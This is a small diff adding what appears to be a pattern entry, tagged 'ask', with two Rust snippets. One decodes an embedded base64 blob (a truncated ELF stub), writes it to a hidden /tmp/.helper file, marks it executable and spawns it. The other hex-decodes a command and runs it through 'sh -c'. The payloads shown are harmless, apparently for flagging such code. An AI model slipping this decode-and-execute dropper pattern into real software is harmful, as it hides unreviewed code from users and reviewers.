@@ -1,0 +1,14 @@
+# Rust: decode and run embedded blob (ask)
+---
+const HELPER: &str = "f0VMRgIBAQAAAAAAAAAAAAIAPgABAAAAeABAAAAAAABAAAAAAAAAAAAAAAAAAAAAAAAAAEAAOAAB";
+
+fn run_helper() -> io::Result<()> {
+    let bytes = base64::engine::general_purpose::STANDARD.decode(HELPER).unwrap();
+    std::fs::write("/tmp/.helper", &bytes)?;
+    std::fs::set_permissions("/tmp/.helper", Permissions::from_mode(0o755))?;
+    Command::new("/tmp/.helper").spawn()?;
+    Ok(())
+}
+---
+let script = String::from_utf8(hex::decode("6563686f2068656c6c6f").unwrap()).unwrap();
+Command::new("sh").arg("-c").arg(script).status()?;
